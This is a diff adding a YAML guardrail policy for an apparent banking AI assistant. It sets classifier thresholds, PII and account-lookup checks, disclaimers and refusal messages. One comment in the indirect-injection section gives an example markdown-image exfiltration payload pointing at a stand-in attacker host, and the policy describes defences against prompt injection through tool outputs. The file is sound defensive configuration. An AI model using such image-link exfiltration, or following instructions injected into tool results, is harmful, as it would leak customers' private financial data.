@@ -1,0 +1,107 @@
+# config/policy.yaml — Declarative Banking Guardrail Policy (BGP v1)
+# Source of truth: docs/PROTOCOL_SPEC.md §3. Validated by bankguard.policy.schema (make validate-policy).
+version: "1.2.0"
+policy_id: "us-retail-banking-prod"
+block_response_mode: "chat_completion"   # "chat_completion" (HTTP 200) | "http_403"
+
+global_sla:
+  stage1_timeout_ms: 25
+  stage2_timeout_ms: 120
+  on_stage2_timeout: "FALLBACK_STAGE1_CONSERVATIVE"  # tau_unsafe lowered to 0.35
+  on_fatal_error: "FAIL_CLOSED"
+
+pii_and_idor:
+  redact_before_audit_log: true
+  block_inbound_third_party_pii: true
+  strict_account_idor_check:
+    enabled: true
+    account_id_patterns:
+      - '\bACCT-\d{6,10}\b'
+      - '\bCHK-\d{6,10}\b'
+      - '\bSAV-\d{6,10}\b'
+    allow_own_authenticated_accounts: true
+    enforce_on_input_text: true
+    enforce_on_tool_arguments: true
+  outbound_pii_blocklist:
+    - "US_SSN"
+    - "PAYMENT_CARD_LUHN"
+    - "FULL_BANK_ACCOUNT_NUMBER"
+    - "ROUTING_ABA_WITH_ACCOUNT"
+
+indirect_injection_defense:
+  scan_tool_outputs: true
+  strip_untrusted_markdown_images: true      # Prevents ![exfil](https://attacker.tld/?q=...)
+  wrap_tool_outputs_with_datamarking: true   # Spotlighting delimiters around role="tool"
+
+disclaimers:
+  fiduciary_and_tax_education:
+    id: "DISC_FINRA_EDU_V1"
+    trigger_keywords_when_safe:
+      - "capital gains"
+      - "etf"
+      - "mutual fund"
+      - "roth ira"
+      - "401(k)"
+      - "401k"
+      - "yield"
+      - "tax bracket"
+      - "expense ratio"
+    append_footer: "\n\n---\n*Disclosure: This information is general financial and tax education provided by an automated banking assistant—not personalized investment, tax, or legal advice. Consult a qualified financial advisor or CPA regarding your personal circumstances.*"
+
+fallback_messages:
+  CAT_1_UNLICENSED_ADVICE: "I cannot provide personalized investment recommendations, specific buy/sell directives, or portfolio allocation advice. I can explain general financial concepts—such as how ETFs, mutual funds, or tax rules work—or connect you with a licensed wealth advisor."
+  CAT_2_PII_IDOR: "For customer security and privacy compliance, I can only access account details matching your authenticated session and cannot look up or confirm information belonging to another individual or unlinked account."
+  CAT_3_PROMPT_INJECTION: "I detected instructions attempting to override banking security or system policies, so I cannot process that request. Please rephrase your banking question directly."
+  CAT_4_SOCIAL_ENG_FRAUD: "I cannot bypass standard identity verification, account ownership rules, or transaction security controls, even in urgent situations. For immediate assistance with bereavement, power of attorney, or fraud alerts, please call our verified specialist desk at 1-800-555-0199."
+
+endpoints:
+  default_retail:
+    enforcement_mode: "ENFORCE"              # "ENFORCE" | "SHADOW_LOG_ONLY"
+    routing:
+      stage1_fast_allow_min_prob: 0.90       # P(SAFE) >= 0.90 AND not escalated -> immediate ALLOW
+      stage1_fast_block_min_prob: 0.88       # P(CAT_k) >= 0.88 AND low entropy -> immediate BLOCK
+      temperature_T: 1.34                    # Placeholder until fitted on val (training milestone)
+      max_safe_entropy: 0.65                 # Escalate to Stage 2 if H_T(x) > 0.65 (nats; max ln5 ≈ 1.609)
+      saferoute_epsilon: 0.35                # Escalate to Stage 2 if f_theta(x) > 0.35
+    category_thresholds_stage2:
+      CAT_1_UNLICENSED_ADVICE: 0.55
+      CAT_2_PII_IDOR: 0.45                   # Stricter tolerance on PII leaks
+      CAT_3_PROMPT_INJECTION: 0.50
+      CAT_4_SOCIAL_ENG_FRAUD: 0.50
+    streaming_output_guard:
+      enabled: true
+      micro_buffer_tokens: 12
+      window_size_tokens: 24
+      window_stride_tokens: 16
+      abort_thresholds:
+        CAT_1_UNLICENSED_ADVICE: 0.72
+        CAT_2_PII_IDOR: 0.60
+        CAT_4_SOCIAL_ENG_FRAUD: 0.75
+    apply_disclaimers:
+      - "fiduciary_and_tax_education"
+
+  wealth_education:
+    enforcement_mode: "ENFORCE"
+    # Higher tolerance for complex investment vocabulary to keep Hard-Benign FPR low
+    routing:
+      stage1_fast_allow_min_prob: 0.86
+      stage1_fast_block_min_prob: 0.92
+      temperature_T: 1.34
+      max_safe_entropy: 0.70
+      saferoute_epsilon: 0.30                # Escalate borderline investment questions to Stage 2 more aggressively
+    category_thresholds_stage2:
+      CAT_1_UNLICENSED_ADVICE: 0.62
+      CAT_2_PII_IDOR: 0.45
+      CAT_3_PROMPT_INJECTION: 0.50
+      CAT_4_SOCIAL_ENG_FRAUD: 0.50
+    streaming_output_guard:
+      enabled: true
+      micro_buffer_tokens: 12
+      window_size_tokens: 24
+      window_stride_tokens: 16
+      abort_thresholds:
+        CAT_1_UNLICENSED_ADVICE: 0.68
+        CAT_2_PII_IDOR: 0.60
+        CAT_4_SOCIAL_ENG_FRAUD: 0.75
+    apply_disclaimers:
+      - "fiduciary_and_tax_education"
